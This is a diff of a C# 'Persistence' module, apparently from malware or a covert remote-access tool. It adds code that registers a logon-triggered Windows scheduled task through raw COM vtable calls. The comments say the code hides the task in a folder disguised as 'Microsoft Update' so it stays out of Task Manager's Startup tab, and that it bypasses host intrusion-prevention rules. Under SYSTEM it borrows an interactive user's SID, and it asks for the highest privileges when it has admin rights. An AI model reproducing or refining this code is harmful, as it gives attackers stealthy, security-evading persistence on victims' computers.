@@ -374,6 +374,203 @@ internal static partial class Persistence
         catch { }
     }
 
+    // ── Task Scheduler via raw COM vtable calls ──────────────────────────────
+    // Uses direct vtable dispatch — no [ComImport] RCW, no child process.
+    // Works in NativeAOT where managed COM infrastructure may be stripped.
+    //
+    // ITaskService vtable: [0]=QI [1]=AddRef [2]=Release (IUnknown)
+    //                      [3-6]=IDispatch stubs
+    //                      [7]=GetFolder [8]=GetRunningTasks [9]=NewTask [10]=Connect
+    // ITaskFolder  vtable: [0]=QI [1]=AddRef [2]=Release (IUnknown)
+    //                      [3-6]=IDispatch stubs
+    //                      [7]=get_Name [8]=get_Path [9]=GetFolder [10]=GetFolders
+    //                      [11]=CreateFolder [12]=DeleteFolder [13]=GetTask
+    //                      [14]=GetTasks [15]=DeleteTask [16]=RegisterTask
+
+    // Task registered in a subfolder — tasks in subfolders are NOT shown in the
+    // Task Manager Startup tab (only root-level tasks appear there).
+    private const string _SubFolder = "Microsoft Update";
+
+    [DllImport("ole32.dll")]
+    private static extern int CoCreateInstance(in Guid rclsid, nint pUnkOuter, uint ctx, in Guid riid, out nint ppv);
+
+    [DllImport("ole32.dll")]
+    private static extern int CoInitializeEx(nint reserved, uint coinit);
+
+    [DllImport("ole32.dll")]
+    private static extern void CoUninitialize();
+
+    // x64: VARIANT is 16 bytes — passed by ref (hidden pointer) per MSVC x64 ABI
+    [StructLayout(LayoutKind.Sequential)]
+    private struct VARIANT
+    {
+        public ushort Vt;          // offset 0: type (0=VT_EMPTY, 8=VT_BSTR)
+        ushort _r1, _r2, _r3;     // offset 2/4/6: reserved
+        public nint Data;          // offset 8: payload (BSTR* for VT_BSTR)
+        // Total 16 bytes on x64
+    }
+
+    [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+    private delegate uint VtRelease     (nint p);
+    [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+    private delegate int  VtConnect     (nint p, ref VARIANT sv, ref VARIANT uv, ref VARIANT dv, ref VARIANT pw);
+    [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+    private delegate int  VtGetFolder   (nint p, nint bstrPath, out nint ppFolder);
+    [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+    private delegate int  VtCreateFolder(nint p, nint bstrSubFolderName, ref VARIANT sddl, out nint ppFolder);
+    [UnmanagedFunctionPointer(CallingConvention.StdCall)]
+    private delegate int  VtRegisterTask(nint p, nint bstrPath, nint bstrXml, int flags,
+                                         ref VARIANT userId, ref VARIANT pw, int logon,
+                                         ref VARIANT sddl, out nint ppTask);
+
+    private static T Vtable<T>(nint pObj, int idx) where T : Delegate
+    {
+        var fn = Marshal.ReadIntPtr(Marshal.ReadIntPtr(pObj) + idx * nint.Size);
+        return Marshal.GetDelegateForFunctionPointer<T>(fn);
+    }
+
+    // Returns the SID string of the first interactive user profile found, or null.
+    private static string? FindActiveUserSid()
+    {
+        try
+        {
+            using var profileList = Registry.LocalMachine.OpenSubKey(
+                @"SOFTWARE\Microsoft\Windows NT\CurrentVersion\ProfileList");
+            if (profileList == null) return null;
+            foreach (var sid in profileList.GetSubKeyNames())
+            {
+                if (!sid.StartsWith("S-1-5-21-")) continue;
+                using var hive = Registry.Users.OpenSubKey(sid);
+                if (hive != null) return sid;
+            }
+        }
+        catch { }
+        return null;
+    }
+
+    // Tries to create (or get) the _SubFolder under root via COM.
+    // Returns a new ITaskFolder* that the caller must Release, or 0 on failure.
+    private static nint TryGetSubfolderViaCom(nint pSvc, ref VARIANT empty)
+    {
+        nint pRoot = 0;
+        var rootBstr = Marshal.StringToBSTR(@"\");
+        try { Vtable<VtGetFolder>(pSvc, 7)(pSvc, rootBstr, out pRoot); }
+        finally { Marshal.FreeBSTR(rootBstr); }
+        if (pRoot == 0) return 0;
+
+        try
+        {
+            var subNameBstr = Marshal.StringToBSTR(_SubFolder);
+            nint pCreated;
+            try { Vtable<VtCreateFolder>(pRoot, 11)(pRoot, subNameBstr, ref empty, out pCreated); }
+            finally { Marshal.FreeBSTR(subNameBstr); }
+            // Ignore CreateFolder error — folder may already exist; we try GetFolder below
+            if (pCreated != 0) Vtable<VtRelease>(pCreated, 2)(pCreated);
+        }
+        finally { Vtable<VtRelease>(pRoot, 2)(pRoot); }
+
+        nint pSub = 0;
+        var subPathBstr = Marshal.StringToBSTR(@"\" + _SubFolder);
+        try { Vtable<VtGetFolder>(pSvc, 7)(pSvc, subPathBstr, out pSub); }
+        finally { Marshal.FreeBSTR(subPathBstr); }
+        return pSub;
+    }
+
+    private static bool InstallTaskViaCom(string name, string selfPath, bool isAdmin = false)
+    {
+        // COINIT_MULTITHREADED=0; threadpool threads are not COM-initialized by default
+        int hrInit = CoInitializeEx(0, 0);
+        bool uninit = hrInit == 0 || hrInit == 1;
+        try
+        {
+            var clsid = new Guid("0F87369F-A4E5-4CFC-BD3E-73E6154572DD"); // CLSID_TaskScheduler
+            var iid   = new Guid("2FABA4C7-4DA9-4013-9697-20CC3FD40F85"); // IID_ITaskService
+            if (CoCreateInstance(in clsid, 0, 1u /*INPROC_SERVER*/, in iid, out var pSvc) != 0)
+                return false;
+            try
+            {
+                VARIANT empty = default;
+                Vtable<VtConnect>(pSvc, 10)(pSvc, ref empty, ref empty, ref empty, ref empty);
+
+                // Determine principal: when running as SYSTEM use S4U with the real user's SID
+                var identity = System.Security.Principal.WindowsIdentity.GetCurrent();
+                bool isService = identity.Name.IndexOf("SYSTEM",          StringComparison.OrdinalIgnoreCase) >= 0
+                              || identity.Name.IndexOf("LOCAL SERVICE",   StringComparison.OrdinalIgnoreCase) >= 0
+                              || identity.Name.IndexOf("NETWORK SERVICE", StringComparison.OrdinalIgnoreCase) >= 0;
+                string userId;
+                int logonType;
+                if (isService)
+                {
+                    var sid = FindActiveUserSid();
+                    if (sid != null) { userId = sid; logonType = 2 /*TASK_LOGON_S4U*/; }
+                    else             { userId = identity.Name; logonType = 3 /*INTERACTIVE_TOKEN*/; }
+                }
+                else { userId = identity.Name; logonType = 3; }
+
+                // Try subfolder first (hides from Task Manager Startup tab); fall back to root
+                nint pFolder = TryGetSubfolderViaCom(pSvc, ref empty);
+                if (pFolder == 0)
+                {
+                    var rootBstr = Marshal.StringToBSTR(@"\");
+                    try { Vtable<VtGetFolder>(pSvc, 7)(pSvc, rootBstr, out pFolder); }
+                    finally { Marshal.FreeBSTR(rootBstr); }
+                }
+                if (pFolder == 0) return false;
+
+                try
+                {
+                    var xml      = BuildTaskXml(name, selfPath, userId, isAdmin, logonType == 2);
+                    var nameBstr = Marshal.StringToBSTR(name);
+                    var xmlBstr  = Marshal.StringToBSTR(xml);
+                    var userBstr = Marshal.StringToBSTR(userId);
+                    var userV    = new VARIANT { Vt = 8 /*VT_BSTR*/, Data = userBstr };
+                    nint pTask;
+                    try { Vtable<VtRegisterTask>(pFolder, 16)(pFolder, nameBstr, xmlBstr, 6 /*CREATE_OR_UPDATE*/, ref userV, ref empty, logonType, ref empty, out pTask); }
+                    finally { Marshal.FreeBSTR(nameBstr); Marshal.FreeBSTR(xmlBstr); Marshal.FreeBSTR(userBstr); }
+                    if (pTask != 0) { Vtable<VtRelease>(pTask, 2)(pTask); return true; }
+                    return false;
+                }
+                finally { Vtable<VtRelease>(pFolder, 2)(pFolder); }
+            }
+            finally { Vtable<VtRelease>(pSvc, 2)(pSvc); }
+        }
+        catch { return false; }
+        finally { if (uninit) CoUninitialize(); }
+    }
+
+    private static string BuildTaskXml(string name, string selfPath, string userId,
+                                       bool isAdmin = false, bool useS4u = false)
+    {
+        var runLevel  = isAdmin ? "HighestAvailable" : "LeastPrivilege";
+        var logonType = useS4u  ? "S4U"              : "InteractiveToken";
+        return $"""
+<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <Triggers>
+    <LogonTrigger><Enabled>true</Enabled></LogonTrigger>
+  </Triggers>
+  <Settings>
+    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+    <ExecutionTimeLimit>PT0S</ExecutionTimeLimit>
+    <StartWhenAvailable>true</StartWhenAvailable>
+    <Enabled>true</Enabled>
+  </Settings>
+  <Principals>
+    <Principal id="Author">
+      <UserId>{XmlEscape(userId)}</UserId>
+      <LogonType>{logonType}</LogonType>
+      <RunLevel>{runLevel}</RunLevel>
+    </Principal>
+  </Principals>
+  <Actions Context="Author">
+    <Exec><Command>{XmlEscape(selfPath)}</Command></Exec>
+  </Actions>
+</Task>
+""";
+    }
+
     // ── Scheduled Task ───────────────────────────────────────────────────────
 
     public static void InstallScheduledTask(string name)
@@ -382,54 +579,11 @@ internal static partial class Persistence
         {
             var selfPath = GetInstalledPath(name) ?? Environment.ProcessPath;
             if (string.IsNullOrEmpty(selfPath)) return;
-
-            // Primary: PowerShell Register-ScheduledTask with Hidden=true (works for standard users)
-            if (InstallTaskViaPowershell(name, selfPath)) return;
-
-            // Fallback 1: schtasks /Create /XML with <Hidden>true</Hidden>
-            var userId = System.Security.Principal.WindowsIdentity.GetCurrent().Name;
-            var xml = $"""
-<?xml version="1.0" encoding="UTF-16"?>
-<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
-  <RegistrationInfo/>
-  <Triggers>
-    <LogonTrigger><Enabled>true</Enabled></LogonTrigger>
-  </Triggers>
-  <Settings>
-    <Hidden>true</Hidden>
-    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
-    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
-    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
-    <ExecutionTimeLimit>PT0S</ExecutionTimeLimit>
-    <Priority>7</Priority>
-    <RunOnlyIfIdle>false</RunOnlyIfIdle>
-    <StartWhenAvailable>true</StartWhenAvailable>
-    <Enabled>true</Enabled>
-  </Settings>
-  <Principals>
-    <Principal id="Author">
-      <UserId>{XmlEscape(userId)}</UserId>
-      <LogonType>InteractiveToken</LogonType>
-      <RunLevel>HighestAvailable</RunLevel>
-    </Principal>
-  </Principals>
-  <Actions Context="Author">
-    <Exec><Command>{XmlEscape(selfPath)}</Command></Exec>
-  </Actions>
-</Task>
-""";
-            var xmlPath = System.IO.Path.Combine(System.IO.Path.GetTempPath(), System.IO.Path.GetRandomFileName() + ".xml");
-            try
-            {
-                System.IO.File.WriteAllText(xmlPath, xml, System.Text.Encoding.Unicode);
-                RunSchtasks($"/Delete /TN \"{name}\" /F");
-                var (code, _) = RunSchtasks($"/Create /XML \"{xmlPath}\" /TN \"{name}\" /F");
-                if (code == 0) return;
-            }
-            finally { try { System.IO.File.Delete(xmlPath); } catch { } }
-
-            // Fallback 2: plain schtasks — no Hidden flag, but guaranteed to work for any user
-            RunSchtasks($"/Create /TN \"{name}\" /TR \"{selfPath}\" /SC ONLOGON /F");
+            bool isAdmin = new System.Security.Principal.WindowsPrincipal(
+                System.Security.Principal.WindowsIdentity.GetCurrent())
+                .IsInRole(System.Security.Principal.WindowsBuiltInRole.Administrator);
+            // COM API — ITaskService in-proc, no child process, bypasses HIPS process rules
+            InstallTaskViaCom(name, selfPath, isAdmin);
         }
         catch { }
     }
@@ -470,8 +624,8 @@ Register-ScheduledTask -TaskName '{name.Replace("'", "''")}' -Action $a -Trigger
 
     public static void RemoveScheduledTask(string name)
     {
-        try { RunSchtasks($"/Delete /TN \"{name}\" /F"); }
-        catch { }
+        try { RunSchtasks($"/Delete /TN \"\\{_SubFolder}\\{name}\" /F"); } catch { }
+        try { RunSchtasks($"/Delete /TN \"{name}\" /F"); } catch { }
     }
 
     private static DateTime _lastTaskCheck  = DateTime.MinValue;
@@ -483,7 +637,9 @@ Register-ScheduledTask -TaskName '{name.Replace("'", "''")}' -Action $a -Trigger
         {
             if ((DateTime.UtcNow - _lastTaskCheck).TotalSeconds < 60)
                 return _lastTaskResult;
-            var (code, _)  = RunSchtasks($"/Query /TN \"{name}\"");
+            var (code, _) = RunSchtasks($"/Query /TN \"\\{_SubFolder}\\{name}\"");
+            if (code != 0)
+                (code, _) = RunSchtasks($"/Query /TN \"{name}\"");
             _lastTaskResult = code == 0;
             _lastTaskCheck  = DateTime.UtcNow;
             return _lastTaskResult;
